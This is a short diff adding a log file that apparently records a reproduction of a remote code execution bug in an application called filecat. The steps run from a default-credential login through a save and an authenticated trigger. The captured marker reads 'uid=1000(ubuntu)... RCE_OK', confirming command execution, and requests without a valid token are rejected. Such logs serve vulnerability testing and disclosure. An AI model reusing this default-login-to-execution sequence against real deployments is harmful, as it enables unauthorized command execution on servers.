@@ -1,0 +1,8 @@
+listener=http://172.31.2.11:33240
+wrongPasswordStatus=200 body={"code":2,"message":"login error"}
+defaultLoginStatus=200 body={"code":0,"data":"c8S4OzgJ8b0IfL70nu1wJAiaIe1OpzPLCn6MjG2SiMG7B6moz4JROuKlfRdX"}
+saveStatus=200 body={"code":0,"data":"1"}
+noAuthTriggerStatus=200 body={"code":2,"message":"失败"} markerAfterNoAuth=ABSENT
+invalidTokenTriggerStatus=200 body={"code":2,"message":"失败"} markerAfterInvalidToken=ABSENT
+authTriggerStatus=200 body={"code":0,"data":"/tmp/filecat-repro-WZqNqj/rce-proof.act"}
+marker="uid=1000(ubuntu) gid=1000(ubuntu) groups=1000(ubuntu),4(adm),24(cdrom),27(sudo),30(dip),105(lxd),987(docker)\nRCE_OK"
